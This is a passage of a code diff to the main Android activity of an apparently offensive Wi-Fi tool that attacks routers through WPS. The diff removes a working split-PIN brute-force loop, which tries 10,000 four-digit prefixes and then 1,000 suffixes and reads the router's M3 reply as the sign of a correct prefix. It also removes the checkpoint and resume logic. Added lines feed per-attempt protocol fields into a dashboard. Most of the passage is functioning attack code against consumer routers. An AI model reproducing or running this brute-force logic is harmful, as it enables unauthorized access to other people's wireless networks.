-     * 阶段 1：后 3 位固定 000，穷举前 4 位（10000 次）
-     * 阶段 2：前 4 位已确认，穷举后 3 位（1000 次，第 8 位是校验位）
-     * 合计 11000 次必然覆盖真 PIN。
-     *
-     * 判据来自 supplicant 日志：正常错 PIN 时 M2D 之后一路静默到超时；
-     * 一旦前 4 位被接受，AP 会回 M3，日志立刻不一样。
-     */
     /**
      * 手动添加目标 BSSID。
      *
@@ -4255,6 +4414,12 @@ public class MainActivity extends Activity {
                             wpsWarnedBssid = null;
                             refreshWpsPickedMeta();
                             renderWpsTargets();
+                            /* 1.9.106 自测发现：手动添加只更新了目标卡，
+                             * 结论带还写着「先选一个目标」、计划还是空的、
+                             * 「开始」还是禁用态 —— 三处都没刷新。 */
+                            refreshWpsButtons();
+                            renderWpsPlanCard();
+                            renderWpsSummary();
                             io.github.wlmosv_png.wpaforge.wps.WpsCapabilityManager.Capability ac =
                                     wpsCapabilityOf(t);
                             Toast.makeText(this, L.s("已添加："
@@ -4362,7 +4527,7 @@ public class MainActivity extends Activity {
      */
     private void doWpsRecon() {
         if (wpsTaskMgr().isRunning()) {
-            Toast.makeText(this, L.s("任务运行中，请先暂停", "Task running - pause first"),
+            Toast.makeText(this, L.s("任务运行中，请先停止", "Task running - stop first"),
                     Toast.LENGTH_SHORT).show();
             return;
         }
@@ -4377,7 +4542,6 @@ public class MainActivity extends Activity {
         wpsLogMgr.clear();
         refreshWpsButtons();
         renderWpsTargets();
-        renderWpsModeList();
         new Thread(this::runWpsRecon, "wps-recon").start();
     }
 
@@ -4489,7 +4653,6 @@ public class MainActivity extends Activity {
             runOnUiThread(() -> {
                 refreshWpsButtons();
                 renderWpsTargets();
-                renderWpsModeList();
             });
         }
     }
@@ -4516,122 +4679,6 @@ public class MainActivity extends Activity {
         return "NOWPS";
     }
 
-    private void runHalfAttack(String bssid) {
-        if (wpsSession.halfPhase == 0) {
-            wpsHalfBssid = bssid;
-            wpsHalfSsid = wpsTargetSsidForMatch();
-            String why = loadHalfState();
-            if (!why.isEmpty()) {
-                // 明确告知原因，绝不静默从头开始 ——「以为在续跑、实际重跑」最误导
-                wpsLog(L.s("[!] 不能续跑：" + why + " → 从阶段 1 头开始（断点保留，可回滚）。",
-                        "[!] cannot resume: " + why + " -> start from phase 1"));
-                wpsSession.halfPhase = 1;
-                wpsSession.halfCursor = 0;
-                wpsHalfCursor1 = 0;
-                wpsSession.halfPrefix = "";
-            }
-            if (wpsSession.halfPhase == 0) wpsSession.halfPhase = 1;
-            if (wpsSession.halfCursor > 0) {
-                wpsLog(L.s("[i] 从断点续跑：阶段 " + wpsSession.halfPhase
-                                + "，已完成 " + wpsSession.halfCursor + "/"
-                                + io.github.wlmosv_png.wpaforge.wps.WpsCandidates.phaseTotal(wpsSession.halfPhase)
-                                + " 个。",
-                        "[i] Resuming from checkpoint: phase " + wpsSession.halfPhase
-                                + " at " + wpsSession.halfCursor + "."));
-            }
-        }
-        wpsLog(L.s("[i] 拆半攻击：阶段 1 穷举前 4 位（10000 次），阶段 2 穷举后 3 位（1000 次）。",
-                "[i] Half-PIN attack: phase 1 = 10k prefixes, phase 2 = 1k suffixes."));
-        while (!wpsCancel && wpsTaskMgr().isRunning()) {
-            if (wpsSession.halfPhase == 2) {
-                if (wpsSession.halfPrefix == null || wpsSession.halfPrefix.length() != 4) {
-                    // 空前缀进阶段 2：每个候选都是 null（stage2Pin 要求 4 位前缀），
-                    // 以前的表现是「静默回退到阶段 1」，而那段前缀被永久跳过 ——
-                    // 拆半「前4位+后3位全覆盖」的保证就这样坏了，且没有任何提示。
-                    wpsLog(L.s("[!] 阶段 2 缺少已确认的前 4 位（断点数据不完整）→ 回阶段 1 重找。",
-                            "[!] phase 2 without a confirmed prefix -> back to phase 1"));
-                    wpsSession.halfPhase = 1;
-                    wpsSession.halfPrefix = "";
-                    wpsSession.halfCursor = wpsHalfCursor1;
-                    saveHalfState();
-                    continue;
-                }
-                int start = wpsSession.halfCursor;
-                java.util.List<String> pins = new java.util.ArrayList<>();
-                for (int i = start; i < Math.min(1000, start + WPS_WEAK_CHUNK); i++) {
-                    String p = io.github.wlmosv_png.wpaforge.wps.WpsCandidates
-                            .stage2Pin(wpsSession.halfPrefix, i);
-                    if (p != null) pins.add(p);
-                }
-                if (pins.isEmpty()) {
-                    wpsLog(L.s("[x] 前 4 位 " + wpsSession.halfPrefix + " 验证失败 → 回阶段 1 继续。",
-                            "[x] prefix " + wpsSession.halfPrefix + " failed -> back to phase 1."));
-                    wpsSession.halfPhase = 1;
-                    wpsSession.halfPrefix = "";
-                    wpsSession.halfCursor = wpsHalfCursor1;
-                    saveHalfState();
-                    continue;
-                }
-                java.util.List<io.github.wlmosv_png.wpaforge.wps.WpsController.Result> rs =
-                        runWpsBatch(pins);
-                // 游标只按**实际处理过**的条数推进（暂停/预算/异常不得跳候选）
-                io.github.wlmosv_png.wpaforge.wps.WpsBatchPlan.Out acc = io.github.wlmosv_png.wpaforge.wps.WpsBatchPlan.account(pins, rs);
-                wpsSession.halfCursor = acc.nextCursor(wpsSession.halfCursor);
-                if (acc.cancelled || acc.mismatched > 0) wpsLog("[i] " + acc.note);
-                saveHalfState();
-            } else {
-                int start = wpsSession.halfCursor;
-                java.util.List<String> pins = new java.util.ArrayList<>();
-                for (int i = start; i < Math.min(10000, start + WPS_WEAK_CHUNK); i++) {
-                    String p = io.github.wlmosv_png.wpaforge.wps.WpsCandidates.stage1Pin(i);
-                    if (p != null) pins.add(p);
-                }
-                if (pins.isEmpty()) {
-                    /* 阶段 1 穷尽（2026-11-15）。
-                     *
-                     * 拆半攻击的全部前提是：AP 在**前 4 位正确**时会给出可辨的半接受反馈，
-                     * 阶段 2 才有前缀可枚举（stage2Pin 需要一个 4 位前缀）。
-                     * 没有这个反馈，阶段 2 在数学上就无法构造 —— 不是漏了一个按钮。
-                     *
-                     * 旧实现在这里只打一行「仍未找到」就 break：用户点「继续」会立刻
-                     * 再次落到同一分支、再次结束，看起来像「点了继续就自动结束」；
-                     * 而状态卡还停在 `判定=RUNNING | 结论=进行中`，与事实不符。
-                     *
-                     * 现在把它变成一个**说得清的终态**：讲清为什么，并给出可执行的后路。 */
-                    wpsLog(L.s("[!] 阶段 1 已试完全部 10000 个前 4 位，且未检测到半接受信号。",
-                            "[!] phase 1 exhausted all 10000 prefixes; no half-accept signal seen."));
-                    wpsLog(L.s("[!] 拆半依赖 AP 的半接受反馈；本 AP 未给出 -> 阶段 2 无前缀可用，无法继续。",
-                            "[!] half-split needs an AP half-accept signal; none seen -> phase 2 has no prefix."));
-                    wpsLog(L.s("[i] 后路：① 改跑「厂商算法 / 内置弱 PIN 表」（不依赖半接受）；"
-                                    + "② 重试阶段 1（部分 AP 的半接受窗口不稳定）；"
-                                    + "③ 完整枚举 10^7 次（本机按现有速度不可行）。",
-                            "[i] Options: (1) vendor algorithm / built-in weak PIN list; "
-                                    + "(2) re-run phase 1; (3) full enumeration (10^7, not feasible here)."));
-                    wpsSession.halfPhase1Exhausted = true;
-                    saveHalfState();
-                    break;
-                }
-                java.util.List<io.github.wlmosv_png.wpaforge.wps.WpsController.Result> rs =
-                        runWpsBatch(pins);
-                io.github.wlmosv_png.wpaforge.wps.WpsBatchPlan.Out acc = io.github.wlmosv_png.wpaforge.wps.WpsBatchPlan.account(pins, rs);
-                wpsSession.halfCursor = acc.nextCursor(wpsSession.halfCursor);
-                wpsHalfCursor1 = wpsSession.halfCursor;
-                if (acc.cancelled || acc.mismatched > 0) wpsLog("[i] " + acc.note);
-                saveHalfState();
-                if (wpsSession.halfPrefixHit) {
-                    wpsLog(L.s("[*] 前 4 位候选：" + wpsSession.halfPrefix + " → 进入阶段 2。",
-                            "[*] prefix candidate " + wpsSession.halfPrefix + " -> phase 2."));
-                    wpsSession.halfPhase = 2;
-                    wpsSession.halfCursor = 0;
-                    wpsSession.halfPrefixHit = false;
-                    saveHalfState();
-                }
-            }
-            runOnUiThread(MainActivity.this::refreshWpsProgress);
-            if (io.github.wlmosv_png.wpaforge.wps.WpsEngine.V_HIT.equals(wpsSession.verdict)) break;
-        }
-    }
-
     /**
      * 主按钮三态：开始 / 暂停 / 继续。
      * 有断点（且是同一个目标、且不是从头）时显示「继续」，避免用户以为要重跑一遍。
@@ -4648,103 +4695,10 @@ public class MainActivity extends Activity {
         wpsStopBtn.setText(ui.stopLabel);
         wpsStopBtn.setEnabled(ui.stopEnabled);
         wpsStopBtn.setAlpha(ui.stopEnabled ? 1f : 0.5f);
-        refreshWpsResumeLine();
-        if (wpsModeList != null) {
-            for (int i = 0; i < wpsModeList.getChildCount(); i++) {
-                wpsModeList.getChildAt(i).setEnabled(!wpsTaskMgr().isRunning());
-            }
-        }
         if (wpsTargetList != null) {
             for (int i = 0; i < wpsTargetList.getChildCount(); i++) {
                 wpsTargetList.getChildAt(i).setEnabled(!wpsTaskMgr().isRunning());
             }
-        }
-    }
-
-    /** 盘上有没有任意断点（只用于「重置进度」按钮的可用性）。 */
-    private boolean hasAnyWpsCheckpoint() {
-        try {
-            io.github.wlmosv_png.wpaforge.wps.WpsCheckpoint.Parse p = wpsCpStore().load();
-            return p.ok();
-        } catch (Throwable t) {
-            return false;
-        }
-    }
-
-    /**
-     * 当前选中的目标 + 当前策略，能不能真的续跑。
-     *
-     * <p>这是「继续」按钮的唯一判据 —— 与真正会执行的
-     * {@link #loadHalfState()} 用同一套校验（loadFor），
-     * 不允许出现「按钮说继续、实际从头跑」。
-     */
-    private boolean wpsResumeReady() {
-        if (wpsTargetMgr.selected() == null) return false;
-        if (wpsMode != 3) return false;      // 只有拆半模式有断点
-        try {
-            return wpsTaskMgr().loadFor(wpsTargetMgr.selected().bssid, wpsTargetSsidForMatch(), wpsMode).ok();
-        } catch (Throwable t) {
-            return false;
-        }
-    }
-
-    /** 断点状态行：讲清「能不能继续、断点属于谁」。 */
-    private void refreshWpsResumeLine() {
-        if (wpsResumeLine == null) return;
-        String line = wpsResumeSummary(wpsResumeReady());
-        // 纯净态兜底：没有目标且没有断点时，禁用主按钮的原因也要可见
-        if (line.isEmpty() && !wpsTaskMgr().isRunning() && wpsStartBtn != null && !wpsStartBtn.isEnabled()) {
-            line = L.s("请先扫描并选择目标", "Scan and pick a target first");
-        }
-        // 2026-11-09：策略不可用时**提前告知**（按钮仍可点，点了会得到结构化结论）
-        if (!wpsTaskMgr().isActive() && wpsTargetMgr.selected() != null) {
-            io.github.wlmosv_png.wpaforge.wps.WpsStrategyManager.Readiness rd =
-                    wpsStrategyReadiness(wpsMode);
-            if (!rd.ready) {
-                String warn = L.s("当前策略不可用：", "current strategy unavailable: ") + rd.reason(true)
-                        + L.s("（仍可点「开始」—— 会直接给出结论，不会空跑）",
-                              " (Start is still enabled - it will conclude immediately, not run idle)");
-                line = line.isEmpty() ? warn : (line + "\n" + warn);
-            }
-        }
-        wpsResumeLine.setText(line);
-        wpsResumeLine.setVisibility(line.isEmpty() ? android.view.View.GONE
-                : android.view.View.VISIBLE);
-    }
-
-    /**
-     * 断点状态的一句话说明。
-     *
-     * @param forToast 用于 Toast 时加上「怎么办」的指引
-     */
-    private String wpsResumeSummary(boolean ready) {
-        try {
-            io.github.wlmosv_png.wpaforge.wps.WpsCheckpoint.Parse all = wpsCpStore().load();
-            if (!all.ok()) return "";
-            io.github.wlmosv_png.wpaforge.wps.WpsCheckpoint cp = all.cp;
-            String tag = cp.bssid == null || cp.bssid.isEmpty() ? "?"
-                    : cp.bssid.substring(Math.max(0, cp.bssid.length() - 5));
-            String base = L.s("断点：" + (cp.ssid == null || cp.ssid.isEmpty() ? "?" : cp.ssid)
-                            + "（" + tag + "）· 策略 " + wpsModeLabel(cp.mode)
-                            + " · 阶段 " + cp.phase + " · 已完成 " + cp.cursor
-                            + "/" + io.github.wlmosv_png.wpaforge.wps.WpsCandidates.phaseTotal(cp.phase),
-                    "checkpoint: " + cp.ssid + " (" + tag + ") mode " + cp.mode
-                            + " phase " + cp.phase + " done " + cp.cursor);
-            if (ready) return base + L.s(" —— 可以点「继续」", " - press Resume");
-            if (wpsTargetMgr.selected() == null) {
-                return base + L.s("\n当前没有选中目标；扫描并选中 " + cp.ssid + " 后即可继续。",
-                        "\nno target selected; scan and pick it to resume.");
-            }
-            if (cp.mode != wpsMode) {
-                return base + L.s("\n当前策略是「" + wpsModeLabel(wpsMode) + "」，与断点不同；"
-                                + "切回该策略才能续跑。",
-                        "\ncurrent strategy differs from the checkpoint.");
-            }
-            String why = cp.mismatchReason(wpsTargetMgr.selected().bssid, wpsTargetSsidForMatch(), wpsMode, true);
-            if (why != null && !why.isEmpty()) return base + "\n" + why;
-            return base;
-        } catch (Throwable t) {
-            return "";
         }
     }
 
@@ -4753,51 +4707,6 @@ public class MainActivity extends Activity {
             return L.s(WPS_MODE_ZH[mode], WPS_MODE_EN[mode]);
         }
         return L.s("未知策略", "unknown");
-    }
-
-    /**
-     * 重置进度前的二次确认。
-     *
-     * <p>修复前「重置进度」按钮就在「继续」旁边，点一下**没有任何确认**就把
-     * 几十小时的进度抹掉（用户反馈的「误触后点击清除，导致重新运行」）。
-     * 现在：先确认，并明确列出「清什么、不清什么」。
-     */
-    private void confirmResetWps() {
-        io.github.wlmosv_png.wpaforge.wps.WpsCheckpoint.Parse p = wpsCpStore().load();
-        String detail = p.ok()
-                ? wpsResumeSummary(false)
-                        + L.s("\n\n将清除：断点（阶段 / 游标 / 前缀）。"
-                                + "\n不会清除：历史任务与命中记录。",
-                        "\n\nClears: checkpoint only."
-                                + "\nKeeps: task history and hit records.")
-                : L.s("当前没有断点可清。历史记录不受影响。",
-                        "No checkpoint to clear. History is untouched.");
-        io.github.wlmosv_png.wpaforge.ui.NetDialog dlg = new io.github.wlmosv_png.wpaforge.ui.NetDialog(this,
-                L.s("重置 WPS 进度？", "Reset WPS progress?"), detail);
-        dlg.setDanger(L.s("重置进度", "Reset"), nd -> doResetWps());
-        dlg.setNegative(L.s("取消", "Cancel"), null);
-        dlg.show();
-    }
-
-    /**
-     * 真正的重置：**只清断点**。
-     *
-     * <p>台账（历史任务与命中）永久保留 —— 重置进度不是删历史。
-     */
-    private void doResetWps() {
-        if (wpsTaskMgr().isRunning()) {
-            wpsCancel = true;
-        }
-        boolean cleared = wpsTaskMgr().clearCheckpoint();
-        wpsHalfCursor1 = 0;
-        wpsSession = null;
-        wpsEnumCursor = 0;
-        refreshWpsProgress();
-        refreshWpsButtons();
-        Toast.makeText(this, cleared
-                        ? L.s("进度已重置（历史记录保留）", "Progress reset (history kept)")
-                        : L.s("没有可清除的断点", "nothing to reset"),
-                Toast.LENGTH_SHORT).show();
     }
 
     // ---------------- 历史与证据（只读入口） ----------------
@@ -4814,9 +4723,7 @@ public class MainActivity extends Activity {
                     .append("  ").append(t.bssid)
                     .append("   ").append(t.status)
                     .append("   ").append(wpsModeLabel(t.mode))
-                    .append("   ").append(L.s("阶段 ", "phase ")).append(t.phase)
-                    .append("   ").append(t.doneCount).append("/")
-                    .append(io.github.wlmosv_png.wpaforge.wps.WpsCandidates.phaseTotal(t.phase));
+                    .append("   ").append(L.s("已试 ", "tried ")).append(t.doneCount);
             if (t.hasHit()) {
                 sb.append('\n').append("    ★ ")
                         .append(L.s("命中 ", "HIT ")).append(t.hitPin);
@@ -4984,6 +4891,16 @@ public class MainActivity extends Activity {
                                 }
                                 io.github.wlmosv_png.wpaforge.wps.WpsEngine.observe(wpsSession,
                                         new io.github.wlmosv_png.wpaforge.wps.WpsEngine.Attempt(r));
+                                /* 1.9.106：协议卡接线（此前 renderWpsProtoCard 定义了却没人调，
+                                 * 于是「走到哪一步」永远停在「等待任务…」）。
+                                 * 这里把每条结果的**字段级**协议事实送进仪表盘。 */
+                                {
+                                    final String fProto = r.proto;
+                                    final int fH1 = r.hash1, fH2 = r.hash2;
+                                    final boolean fM2d = r.evM2D, fAfter = r.evAfterM2D;
+                                    runOnUiThread(() -> renderWpsProtoCard(
+                                            fProto, fH1, fH2, fM2d, fAfter));
+                                }
                                 // 统计：每次结果实时累计并原子落盘（跨进程可恢复）
                                 wpsStatsAdd(r.status, r.hitVerdict, r.elapsedMs, r.pin);
                                 // 退避（2026-11-15）：被拒 / 超时 → 记一笔，够了就安排暂停。
@@ -5043,11 +4960,6 @@ public class MainActivity extends Activity {
                                         + "  " + r.elapsedMs + "ms"
                                         + (r.wpsSession ? "  [WPS]" : "")
                                         + "  assoc=" + r.assocCount + "/" + r.maxAssocMs + "ms");
-                                if (r.halfPrefixAccepted() && wpsSession != null
-                                        && wpsSession.halfPhase == 1 && r.pin.length() >= 4) {
-                                    wpsSession.halfPrefix = r.pin.substring(0, 4);
-                                    wpsSession.halfPrefixHit = true;
-                                }
                                 if (!wasReal && wpsSession != null && wpsSession.everRealWps) {
                                     wpsLog(L.s("  ★★ 真实 WPS 交换确认（关联 "
                                                     + String.format(java.util.Locale.US, "%.1f", r.maxAssocMs / 1000.0)
